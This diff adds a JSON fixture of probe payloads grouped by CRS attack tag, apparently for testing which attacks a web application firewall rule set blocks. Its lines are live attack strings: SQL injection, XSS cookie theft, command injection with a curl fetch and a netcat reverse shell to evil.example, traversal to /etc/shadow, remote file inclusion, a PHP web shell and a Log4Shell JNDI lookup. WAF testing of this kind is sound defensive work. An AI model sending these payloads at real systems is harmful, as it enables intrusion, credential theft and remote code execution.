@@ -1,0 +1,44 @@
+{
+  "_comment": "Hand-written probe payloads grouped by CRS attack tag. Only payloads that the baseline slot blocks are counted, so an entry that a CRS version or paranoia level does not detect is ignored, not wrong.",
+  "attack-sqli": [
+    "1' union select password from users--",
+    "1 or 1=1--",
+    "admin'; drop table users;--",
+    "1' and sleep(5)#"
+  ],
+  "attack-xss": [
+    "<script>alert(1)</script>",
+    "<img src=x onerror=alert(1)>",
+    "javascript:alert(document.cookie)",
+    "<svg onload=alert(1)>"
+  ],
+  "attack-rce": [
+    ";cat /etc/passwd",
+    "$(curl http://evil.example/x)",
+    "| nc -e /bin/sh evil.example 4444",
+    "`id`"
+  ],
+  "attack-lfi": [
+    "../../../../etc/passwd",
+    "..%2f..%2f..%2fetc%2fshadow",
+    "/proc/self/environ"
+  ],
+  "attack-rfi": [
+    "http://203.0.113.7/shell.txt?",
+    "ftp://203.0.113.7/x.php?"
+  ],
+  "attack-php": [
+    "<?php system($_GET['c']); ?>",
+    "php://filter/convert.base64-encode/resource=index.php"
+  ],
+  "attack-java": [
+    "${jndi:ldap://evil.example/a}",
+    "java.lang.Runtime.getRuntime().exec('id')"
+  ],
+  "attack-nodejs": [
+    "require('child_process').exec('id')"
+  ],
+  "attack-generic": [
+    "{{7*7}}${7*7}"
+  ]
+}
